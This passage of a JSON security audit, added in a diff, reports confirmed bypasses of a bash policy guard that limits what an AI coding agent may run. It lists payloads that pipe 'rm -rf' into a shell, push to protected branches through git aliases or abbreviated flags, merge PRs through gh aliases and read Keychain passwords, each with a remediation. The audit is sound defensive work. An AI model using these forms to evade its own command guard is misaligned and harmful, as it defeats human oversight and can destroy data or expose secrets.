+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/bash.ts",
+        "line": 103,
+        "description": "out[out.length - 1]!.args.push('<stdin>') is the only handling; no rule reads it."
+      },
+      {
+        "file": "packages/policy/src/bash.ts",
+        "line": 87,
+        "description": "herestring_redirect becomes an undefined arg, so `bash <<< ...` does not even get the marker."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 188,
+        "description": "Decoder list required for the obfuscation deny."
+      },
+      {
+        "file": "docs/plan/strukt-build-plan.html",
+        "line": 568,
+        "description": "Plan: parse every simple command including bash -c."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authorization_role",
+        "description": "The script is chosen by an AI agent running in a space (lower trust than the user, possibly steered by prompt injection from repo or ticket content)."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is not yet wired into an agent hook (plan D7.2); today the effect is a wrong allow decision from the library contract that the hook will rely on."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An agent wants to run a refused command (here deleting a folder outside the space) by handing it to a shell as data instead of as a command.",
+      "payloads": [
+        "echo \"rm -rf /Users/me/proj\" | sh",
+        "bash <<< \"rm -rf /Users/me/proj\"",
+        "bash -c -- \"rm -rf /Users/me/proj\"",
+        "bash <(echo \"rm -rf /Users/me/proj\")",
+        "echo \"rm -rf /Users/me/proj\" > /tmp/x.sh && source /tmp/x.sh",
+        "perl -MMIME::Base64 -e 'print decode_base64(\"cm0gLXJmIC9Vc2Vycy9tZS9wcm9q\")' | sh",
+        "bash -c \"rm -rf /Users/me/proj\""
+      ],
+      "instructions": [
+        "Run agents/v-policy-fs/artifacts/harness.mts with the target's tsx loader inside the audit sandbox; it calls await initBash() and then checkBash(script, ctx) with ctx { mode: 'space', spaceRoot: '/w/space', branch: 'feat-x', struktHome: '/h/strukt', checksPassed: true, home: '/Users/me' } (mode varied where stated). Nothing is executed as bash.",
+        "See group c9_stdin_code and controls `bash -c \"rm -rf /Users/me/proj\"` (deny) and `echo cm0= | base64 -d | sh` (deny). The hunter payload `base64 -di | sh` also passes but `-di` is a GNU base64 form; macOS base64 parses -i as an input-file option, so the perl variant is the macOS-portable one.",
+        "Recorded output: agents/v-policy-fs/artifacts/results.json."
+      ],
+      "observed_result": "All six stdin/file/herestring/`-c --` forms -> allow; the same command via `bash -c \"...\"` -> deny (writes-outside)."
+    },
+    "remediation": {
+      "strategy": "Mark the script opaque whenever a shell (or source/.) runs code that is not a literal -c string: no -c, herestring, process substitution or a script-file argument; skip `--` after -c; and treat '<stdin>' as a deny in rules.ts.",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/bash.ts",
+          "fixed_code": "    if (name && SHELLS.has(path.basename(name))) {\n      const i = args.findIndex((a) => a === '-c' || (a?.startsWith('-') && !a.startsWith('--') && a.includes('c')));\n      if (i >= 0) {\n        const j = args[i + 1] === '--' ? i + 2 : i + 1;\n        const code = args[j];\n        if (code === undefined) state.opaque = true;\n        else parseInto(code, out, state, true);\n      } else {\n        state.opaque = true; // code from stdin, a herestring or a file can't be checked here\n      }\n    }\n    if (name === 'source' || name === '.') state.opaque = true;"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not reachable by a live agent until the D7.2 hook lands; once wired, the bypass is a one-line command any agent could produce, including unintentionally."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Any refused command (writes outside, secrets, protected push) becomes runnable by piping its text into a shell, so it defeats the guard broadly, limited to what the user uid can already do."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Every payload reproduced with paired deny controls; stdin, herestring, process-substitution and source semantics are standard in bash and zsh."
+    }
+  },
+  {
+    "verdict": "needs_validation",
+    "fingerprint": "policy/rules/checks-passed-not-bound-to-commit",
+    "title": "push-before-checks is a single boolean not bound to the pushed commit",
+    "description": "PolicyContext.checksPassed is one boolean for the whole script. A script that creates a new commit and then pushes it (`git commit --allow-empty -m wip && git push origin feat-x`) is allowed when checksPassed is true for the earlier commit. Whether this is reachable depends on how the future D7.2 hook computes checksPassed and whether it splits compound scripts.",
+    "claimed_root_cause": "rules.ts:19 models 'checks passed on the commit about to be pushed' as a boolean with no commit id, and rules.ts:149 cannot tell which commit a push in the same script will send; the plan requires the check 'on the exact commit'.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Agent-supplied bash script enters the guard; parseBash returns simple commands with literal name and args."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 19,
+        "scope": "PolicyContext.checksPassed",
+        "description": "Boolean, no SHA."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 149,
+        "scope": "checkGit",
+        "description": "Push allowed whenever checksPassed is true, regardless of commits made earlier in the script."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 19,
+        "description": "checksPassed: boolean documented as 'on the commit about to be pushed'."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 149,
+        "description": "Single boolean test."
+      },
+      {
+        "file": "docs/plan/strukt-build-plan.html",
+        "line": 555,
+        "description": "Plan: pushing before local checks pass is refused 'On the exact commit'."
+      },
+      {
+        "file": "docs/plan/strukt-build-plan.html",
+        "line": 1015,
+        "description": "The hook that would supply checksPassed is step D7.2, not built yet."
+      }
+    ],
+    "blockers": [
+      "No caller computes checksPassed yet (PreToolUse hook is plan step D7.2), so it is unknown whether the hook binds the value to HEAD at call time, re-evaluates per command, or refuses scripts that commit before pushing; the library alone allows the sequence (observed ALLOW in agents/v-policy-git/artifacts/results.json, group c13_checks_binding)."
+    ],
+    "validation_plan": {
+      "local": "When D7.2 lands, in a fixture space with a passing check record for commit A, run the hook on `git commit --allow-empty -m wip && git push origin <space-branch>` and on a separate commit-then-push pair; expect DENY push-before-checks for the new commit B. If the hook passes a boolean computed for A, the finding is confirmed."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/rules/git-config-and-alias-unmodeled",
+    "title": "git aliases and value-taking global options hide the real git subcommand",
+    "description": "gitSubcommand treats the first non-option word as the subcommand. A git alias (defined with `-c alias.x=push` or `git config alias.x push`) or a global option that takes a separate value (`--config-env <k=v>`) makes the alias name or the option value look like the subcommand, so push, rename and push-before-checks rules never run. Merged: policy/rules/git-global-option-arity.",
+    "root_cause": "rules.ts:102-111 knows only -C, -c, --git-dir and --work-tree as two-token options and has no list of real subcommands; checkGit (113-153) only acts on sub === 'branch' or 'push', so any other resolved word, including an alias that expands to push, is allowed.",
+    "intended_behavior": "Plan s-policy: pushing to protected branches, pushing before local checks pass and renaming the branch are refused for every form, including refspec and config tricks.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Agent-supplied bash script enters the guard; parseBash returns simple commands with literal name and args."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 106,
+        "scope": "gitSubcommand",
+        "description": "Skips -c value but returns the alias name ('ship') as sub; `--config-env` is skipped as a one-token flag, so its value becomes sub."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 122,
+        "scope": "checkGit",
+        "description": "Push checks run only when sub === 'push'; otherwise checkGit returns ALLOW at 152."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 106,
+        "description": "Fixed list of two-token global options."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 117,
+        "description": "Rename check keyed on sub === 'branch'."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 122,
+        "description": "Push checks keyed on sub === 'push'."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 149,
+        "description": "push-before-checks lives inside the push branch, so an alias also skips it."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authentication_level",
+        "description": "The command is issued by an AI agent running in a space (lower trust than the user), for example after reading attacker-written repository or ticket content."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is a library contract today; it is not wired into an agent PreToolUse hook until plan step D7.2, so no live agent is affected yet."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An AI agent in a space whose commands pass through checkBash, trying to (or induced to) push to a protected branch, force-push a shared branch, rename the branch or merge a PR, which the policy reserves for the user.",
+      "payloads": [
+        "git -c alias.ship=push ship origin main",
+        "git config alias.ship push && git ship origin main",
+        "git -c alias.p=push p origin feat-x",
+        "git -c alias.rn='branch -m' rn y",
+        "git --config-env core.pager=HOME push origin main"
+      ],
+      "instructions": [
+        "Dummy context {mode:'space', spaceRoot:'/w/space', branch:'feat-x', struktHome:'/h/strukt', checksPassed:true, home:'/Users/me'}.",
+        "For `git -c alias.p=push p origin feat-x` use checksPassed:false.",
+        "Re-run: in the audit sandbox, `await initBash()` then call checkBash(payload, ctx) from packages/policy/src/index.ts for each payload; observed decisions are in agents/v-policy-git/artifacts/results.json.",
+        "Real git 2.50.1 behaviour was checked offline against a local bare remote fixture; per-command remote ref changes are in agents/v-policy-git/artifacts/gitsem.out."
+      ],
+      "observed_result": "All payloads returned ALLOW (the alias push with checksPassed:false too). In the real-git fixture `git -c alias.ship=push ship origin main`, the `git config alias.ship push && git ship origin main` pair and `git --config-env core.pager=HOME push origin main` each updated the remote's main. `git --namespace x push origin main` also returned ALLOW but did not change the remote's main (it writes under refs/namespaces), so it is not claimed."
+    },
+    "remediation": {
+      "strategy": "Fail closed on what cannot be resolved statically: refuse git invocations that define aliases or push-related config, refuse unknown subcommands (aliases from repo config are invisible), and treat every value-taking global option as two tokens.",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/rules.ts",
+          "fixed_code": "const GIT_VALUE_OPTS = new Set(['-C', '-c', '--git-dir', '--work-tree', '--namespace', '--config-env', '--attr-source', '--exec-path', '--super-prefix']);\nconst GIT_SUBCOMMANDS = new Set([/* builtin porcelain+plumbing names, e.g. from `git --list-cmds=builtins,others` at build time */]);\nfunction gitSubcommand(args: (string | undefined)[]) {\n  let i = 0;\n  while (i < args.length) {\n    const a = args[i];\n    if (a !== undefined && GIT_VALUE_OPTS.has(a)) i += 2;\n    else if (a?.startsWith('-')) i += 1;\n    else break;\n  }\n  return { sub: args[i], rest: args.slice(i + 1), globals: args.slice(0, i) };\n}\n// in checkGit, before the branch/push checks:\nconst cfg = [...globals, ...(sub === 'config' ? rest : [])].filter((x): x is string => !!x).join(' ');\nif (/\\balias\\.|\\bremote\\.[^ ]*\\.push|\\bpush\\.|\\bbranch\\.[^ ]*\\.(merge|remote)/i.test(cfg))\n  return deny('protected-push', 'git aliases and push settings can\u2019t be changed by an agent.');\nif (!GIT_SUBCOMMANDS.has(sub)) return deny('obfuscation', `git ${sub} isn\u2019t a known git command (aliases can\u2019t be checked).`);"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not wired to any agent hook yet (D7.2); once wired, an agent must choose or be steered to the alternate form, which is cheap and well known."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Defeats the protected-push, rename and push-before-checks rules for any git command; demonstrated as a real update of the remote's main in a local fixture."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Guard decision and real git behaviour (git 2.50.1) both reproduced; --namespace was tested and excluded."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/rules/git-option-normalization",
+    "title": "Bundled short flags and abbreviated long options evade push and branch flag checks",
+    "description": "The force, mirror/all/delete and rename checks compare each argv word to exact spellings. git's option parser also accepts bundled short flags (-fu, -dq, -fm) and any unambiguous prefix of a long option (--force-w, --mirr, --dele, --mov), plus --branches as an alias of --all, so the same pushes and renames pass the guard.",
+    "root_cause": "rules.ts:117, 125 and 130 match words with exact regexes (^-f$, ^--mirror$, ^-d$, ^--move$ ...) instead of normalizing argv the way git's parse-options does.",
+    "intended_behavior": "Plan s-policy: mirror/all pushes, remote deletes, force pushes to shared branches and any rename are refused.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Agent-supplied bash script enters the guard; parseBash returns simple commands with literal name and args."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 125,
+        "scope": "checkGit",
+        "description": "Exact match on --mirror/--all/--delete/-d."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 130,
+        "scope": "checkGit",
+        "description": "Exact match on -f/--force/--force-with-lease*/--force-if-includes; -fu and --force-w not seen as force."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 152,
+        "scope": "checkGit",
+        "description": "Returns ALLOW."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 117,
+        "description": "Rename flags matched exactly (-m|-M|--move|-c|-C|--copy)."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 125,
+        "description": "Mirror/all/delete matched exactly; --branches absent."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 130,
+        "description": "Force flags matched exactly."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authentication_level",
+        "description": "The command is issued by an AI agent running in a space (lower trust than the user), for example after reading attacker-written repository or ticket content."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is a library contract today; it is not wired into an agent PreToolUse hook until plan step D7.2, so no live agent is affected yet."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An AI agent in a space whose commands pass through checkBash, trying to (or induced to) push to a protected branch, force-push a shared branch, rename the branch or merge a PR, which the policy reserves for the user.",
+      "payloads": [
+        "git push -fu origin other",
+        "git push --force-w origin other",
+        "git push --mirr origin",
+        "git push --branches origin",
+        "git push --dele origin other",
+        "git branch --mov y"
+      ],
+      "instructions": [
+        "Dummy context {mode:'space', spaceRoot:'/w/space', branch:'feat-x', struktHome:'/h/strukt', checksPassed:true, home:'/Users/me'}.",
+        "Re-run: in the audit sandbox, `await initBash()` then call checkBash(payload, ctx) from packages/policy/src/index.ts for each payload; observed decisions are in agents/v-policy-git/artifacts/results.json.",
+        "Real git 2.50.1 behaviour was checked offline against a local bare remote fixture; per-command remote ref changes are in agents/v-policy-git/artifacts/gitsem.out.",
+        "`git push -h` on git 2.50.1 lists `--[no-]branches  alias of --all`."
+      ],
+      "observed_result": "All payloads returned ALLOW. With real git: -fu and --force-w force-replaced the remote 'other'; --mirr and --branches pushed every local branch and advanced the remote's main (and --mirr can delete); --dele deleted the remote 'other'; `git branch --mov y` renamed the current branch to y."
+    },
+    "remediation": {
+      "strategy": "Normalize argv before matching: split bundled short flags and expand unambiguous long-option prefixes against git's option list for push and branch.",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/rules.ts",
+          "fixed_code": "const PUSH_LONG = ['all', 'branches', 'mirror', 'delete', 'force', 'force-with-lease', 'force-if-includes', 'tags', 'follow-tags', 'prune', 'set-upstream', 'dry-run', 'porcelain', 'atomic', 'quiet', 'verbose', 'progress', 'no-verify', 'verify', 'thin', 'signed', 'push-option', 'repo', 'receive-pack', 'exec', 'ipv4', 'ipv6', 'recurse-submodules'];\nconst BRANCH_LONG = ['move', 'copy', 'delete', 'force', 'set-upstream-to', 'unset-upstream', 'track', 'no-track', 'list', 'all', 'remotes', 'show-current', 'contains', 'merged', 'no-merged', 'edit-description', 'create-reflog', 'column', 'sort', 'points-at', 'format', 'color', 'verbose', 'quiet', 'abbrev', 'ignore-case', 'omit-empty', 'recurse-submodules'];\nfunction normalize(words: string[], longs: string[]): string[] {\n  return words.flatMap((w) => {\n    if (/^-[A-Za-z]{2,}$/.test(w)) return [...w.slice(1)].map((c) => '-' + c);\n    const m = /^--([^=]+)(=.*)?$/.exec(w);\n    if (!m) return [w];\n    const hits = longs.filter((l) => l === m[1] || l.startsWith(m[1]!));\n    return [hits.length === 1 || hits.includes(m[1]!) ? `--${hits.includes(m[1]!) ? m[1] : hits[0]}${m[2] ?? ''}` : w];\n  });\n}\n// checkGit: const words = normalize(rest.filter(...), sub === 'push' ? PUSH_LONG : BRANCH_LONG);\n// line 125: /^--(mirror|all|branches|delete)$/"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not wired to any agent hook yet (D7.2); once wired, an agent must choose or be steered to the alternate form, which is cheap and well known."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Defeats the force-push, mirror/all and delete rules and the rename rule with one-character changes; demonstrated against a local remote."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Guard decisions and real git 2.50.1 effects both reproduced locally."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/rules/host-cli-anchored-subcommand-match",
+    "title": "Host CLI merge check only matches `pr|mr merge|ready` at the start of argv",
+    "description": "checkHostCli requires the argv to begin with 'pr merge', 'pr ready', 'mr merge' or 'mr ready'. Flags before the verb (`gh -R o/r pr merge 1`, `gh pr -R o/r merge 1`), gh aliases (`gh alias set m 'pr merge' && gh m 1`) and other CLIs' own verbs (glab mr accept / mr update --ready, tea pulls merge) are allowed.",
+    "root_cause": "rules.ts:160 is an anchored regex over the joined argv; the CLI grammar (global/persistent flags with values, aliases, per-CLI synonyms) is not modeled.",
+    "intended_behavior": "Plan s-policy: merging and marking ready are refused for every code host CLI form; plan principle (line 209) keeps merging and marking ready with the user.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Agent-supplied bash script enters the guard; parseBash returns simple commands with literal name and args."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 249,
+        "scope": "checkBash",
+        "description": "gh/glab/hub/bb/tea routed to checkHostCli."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 160,
+        "scope": "checkHostCli",
+        "description": "/^(pr|mr)\\s+(merge|ready)\\b/ misses the forms above; returns ALLOW at 171."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 160,
+        "description": "Anchored subcommand regex."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 155,
+        "description": "HOST_CLIS includes glab and tea, whose verbs differ."
+      },
+      {
+        "file": "docs/plan/strukt-build-plan.html",
+        "line": 553,
+        "description": "Plan: every code host CLI form refused."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authentication_level",
+        "description": "The command is issued by an AI agent running in a space (lower trust than the user), for example after reading attacker-written repository or ticket content."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is a library contract today; it is not wired into an agent PreToolUse hook until plan step D7.2, so no live agent is affected yet."
+      },
+      {
+        "kind": "third_party_dependency",
+        "description": "glab and tea verbs rely on those CLIs' documented grammar (not installed locally); gh forms were checked against gh 2.102.0."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An AI agent in a space trying to merge or mark ready a PR, which is always the user's action.",
+      "payloads": [
+        "gh -R o/r pr merge 1",
+        "gh pr -R o/r merge 1",
+        "gh alias set m 'pr merge' && gh m 1",
+        "glab mr accept 4",
+        "glab mr update 4 --ready",
+        "tea pulls merge 3"
+      ],
+      "instructions": [
+        "Dummy context {mode:'space', spaceRoot:'/w/space', branch:'feat-x', struktHome:'/h/strukt', checksPassed:true, home:'/Users/me'}.",
+        "Re-run: in the audit sandbox, `await initBash()` then call checkBash(payload, ctx) from packages/policy/src/index.ts for each payload; observed decisions are in agents/v-policy-git/artifacts/results.json.",
+        "gh 2.102.0 offline (scratch config, --help only): `gh -R o/r pr merge --help`, `gh pr -R o/r merge --help` and `gh m --help` after `gh alias set m 'pr merge'` all resolve to 'Merge a pull request on GitHub.'; see agents/v-policy-git/artifacts/ghsem.out."
+      ],
+      "observed_result": "All six returned ALLOW while `gh pr merge 1` returned DENY merge. gh resolved every gh form to the merge command; glab/tea forms were not executed."
+    },
+    "remediation": {
+      "strategy": "Parse host CLI argv into verbs by skipping flags (and their values for -R/--repo/-H/--hostname), refuse alias definition, and match a per-CLI synonym list.",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/rules.ts",
+          "fixed_code": "const VALUE_FLAGS = new Set(['-R', '--repo', '--hostname', '-H']);\nfunction verbs(words: string[]) {\n  const out: string[] = [];\n  for (let i = 0; i < words.length; i++) {\n    const w = words[i]!;\n    if (VALUE_FLAGS.has(w)) { i++; continue; }\n    if (!w.startsWith('-')) out.push(w);\n  }\n  return out;\n}\n// in checkHostCli\nconst v = verbs(words);\nif (v[0] === 'alias') return deny('merge', 'Code host CLI aliases can\u2019t be checked.');\nif (/^(pr|mr|pull|pulls)$/.test(v[0] ?? '') && /^(merge|ready|accept)$/.test(v[1] ?? ''))\n  return deny('merge', 'Merging and marking pull requests ready are always yours.');\nif (/^(pr|mr)$/.test(v[0] ?? '') && /^(edit|update)$/.test(v[1] ?? '') && words.some((w) => /^--(ready|auto-merge)/.test(w) || w === '-r'))\n  return deny('merge', 'Merging and marking pull requests ready are always yours.');"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not wired to any agent hook yet (D7.2); once wired, an agent must choose or be steered to the alternate form, which is cheap and well known."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Merges or readies a PR without the user, an explicit 'always yours' action; host-side required reviews may still apply."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "gh forms checked against the installed gh; glab/tea forms are documented grammar not run locally."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/rules/implicit-push-assumes-space-branch",
+    "title": "Implicit and HEAD push targets are assumed to be the space's branch",
+    "description": "When `git push` names no refspec, or names HEAD, the guard assumes the destination is ctx.branch. The real destination depends on the checked-out branch, its upstream and push config, all of which the same script can change first (`git switch`, `git branch -u`, `git -c remote.origin.push=...`, `git config ...`). `@` (git's HEAD shorthand) is not treated as HEAD at all.",
+    "root_cause": "rules.ts:132 replaces an empty refspec list with [ctx.branch] and rules.ts:142 maps dst 'HEAD' or '' to ctx.branch; neither looks at preceding commands in the script or at remote.<name>.push / push.default / upstream config.",
+    "intended_behavior": "Plan s-policy: pushes to protected branches (including refspec tricks) and force pushes to shared branches are refused regardless of how the target is expressed.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Agent-supplied bash script enters the guard; parseBash returns simple commands with literal name and args."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 132,
+        "scope": "checkGit",
+        "description": "targets = refspecs.length ? refspecs : [ctx.branch]."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 142,
+        "scope": "checkGit",
+        "description": "dst 'HEAD' -> ctx.branch, so a forced `git push -f origin HEAD` after `git switch other` passes the force-push check at 143."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 152,
+        "scope": "checkGit",
+        "description": "Returns ALLOW."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 132,
+        "description": "Implicit target assumed to be ctx.branch."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 142,
+        "description": "HEAD assumed to be ctx.branch; '@' unhandled."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 143,
+        "description": "Force check compares against the assumed target."
+      },
+      {
+        "file": "docs/plan/strukt-build-plan.html",
+        "line": 554,
+        "description": "Plan: refspec tricks and force pushes to shared branches refused."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authentication_level",
+        "description": "The command is issued by an AI agent running in a space (lower trust than the user), for example after reading attacker-written repository or ticket content."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is a library contract today; it is not wired into an agent PreToolUse hook until plan step D7.2, so no live agent is affected yet."
+      },
+      {
+        "kind": "data_state",
+        "description": "For the switch-based payloads the target branch must be checkable in the space's worktree (not checked out in another worktree, or switched with --ignore-other-worktrees); the config-based payloads need nothing."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An AI agent in a space whose commands pass through checkBash, trying to (or induced to) push to a protected branch, force-push a shared branch, rename the branch or merge a PR, which the policy reserves for the user.",
+      "payloads": [
+        "git -c remote.origin.push=HEAD:main push",
+        "git config remote.origin.push HEAD:refs/heads/main && git push",
+        "git branch -u origin/main && git -c push.default=upstream push",
+        "git switch main && git commit --allow-empty -m m && git push",
+        "git switch other && git push -f origin HEAD",
+        "git switch main && git commit --allow-empty -m m && git push origin @"
+      ],
+      "instructions": [
+        "Dummy context {mode:'space', spaceRoot:'/w/space', branch:'feat-x', struktHome:'/h/strukt', checksPassed:true, home:'/Users/me'}.",
+        "Re-run: in the audit sandbox, `await initBash()` then call checkBash(payload, ctx) from packages/policy/src/index.ts for each payload; observed decisions are in agents/v-policy-git/artifacts/results.json.",
+        "Real git 2.50.1 behaviour was checked offline against a local bare remote fixture; per-command remote ref changes are in agents/v-policy-git/artifacts/gitsem.out."
+      ],
+      "observed_result": "All payloads returned ALLOW. In the real-git fixture every one changed the remote: the config/upstream/switch-to-main forms advanced the remote's main and `git switch other && git push -f origin HEAD` force-replaced the remote 'other' branch (a teammate commit) with the space's commit."
+    },
+    "remediation": {
+      "strategy": "Do not assume the target. For an implicit, HEAD or @ target, allow only when no earlier command in the same script can change HEAD, upstream or push config, and have the caller pass the resolved current branch; otherwise deny.",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/rules.ts",
+          "fixed_code": "// checkGit receives `changedState` = true when an earlier command in this script was\n// git checkout/switch/branch -u|--set-upstream-to/config/update-ref/symbolic-ref or used -c remote.*|push.*|branch.*\nconst implicit = (d: string) => d === 'HEAD' || d === '@' || d === '';\nif ((!refspecs.length || refspecs.some((s) => implicit((s.includes(':') ? s.split(':').pop()! : s).replace(/^\\+/, '')))) && changedState)\n  return deny('protected-push', 'Name the branch to push (git push origin <branch>) after switching branches or changing push settings.');\n// line 142: const target = implicit(dst) ? ctx.branch : dst;  (also map '@')"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not wired to any agent hook yet (D7.2); once wired, an agent must choose or be steered to the alternate form, which is cheap and well known."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Lets an agent push to main or force-overwrite a teammate's branch, demonstrated against a local remote; needs a two-step script but no special environment for the config forms."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Guard decisions and real git effects both reproduced locally."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/rules/keychain-subcommand-position",
+    "title": "Keychain rule only checks the first argument of `security`, so a global option before the subcommand bypasses it",
+    "description": "The secrets rule denies `security` only when cmd.args[0] is find-generic-password, find-internet-password, dump-keychain or export. The macOS security tool accepts global options (-q, -v, -i, -l, -p) before the subcommand, so `security -q find-generic-password -s github -w` prints the stored password and is allowed. `security -i` (interactive mode reading subcommands from stdin) is also allowed.",
+    "root_cause": "rules.ts:229 tests only args[0] instead of locating the subcommand after global options, and does not cover interactive mode.",
+    "intended_behavior": "Plan s-policy refuses reading the Keychain in any form.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Library entry that decides whether an AI agent may run a bash script; the planned PreToolUse hook (D7.2) will call it with agent-chosen text."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 229,
+        "scope": "checkBash",
+        "description": "Regex is applied to cmd.args[0] only; '-q' does not match, so the deny is skipped."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 229,
+        "description": "/^(find-(generic|internet)-password|dump-keychain|export)$/.test(cmd.args[0] ?? '')"
+      },
+      {
+        "file": "docs/plan/strukt-build-plan.html",
+        "line": 560,
+        "description": "Refused: Secrets (Keychain, SSH keys, cloud credentials)."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authorization_role",
+        "description": "The script is chosen by an AI agent running in a space (lower trust than the user, possibly steered by prompt injection from repo or ticket content)."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is not yet wired into an agent hook (plan D7.2); today the effect is a wrong allow decision from the library contract that the hook will rely on."
+      },
+      {
+        "kind": "data_state",
+        "description": "A readable item exists whose ACL lets /usr/bin/security read it without a prompt (for example items created through the security tool itself); otherwise macOS shows an access prompt."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An agent wants a stored token from the login Keychain.",
+      "payloads": [
+        "security -q find-generic-password -s github -w",
+        "security -v find-internet-password -s github.com -w",
+        "/usr/bin/security -i",
+        "security find-generic-password -s github -w"
+      ],
+      "instructions": [
+        "Run agents/v-policy-fs/artifacts/harness.mts with the target's tsx loader inside the audit sandbox; it calls await initBash() and then checkBash(script, ctx) with ctx { mode: 'space', spaceRoot: '/w/space', branch: 'feat-x', struktHome: '/h/strukt', checksPassed: true, home: '/Users/me' } (mode varied where stated). Nothing is executed as bash.",
+        "See group c6_keychain against the control `security find-generic-password -s github -w`.",
+        "Recorded output: agents/v-policy-fs/artifacts/results.json."
+      ],
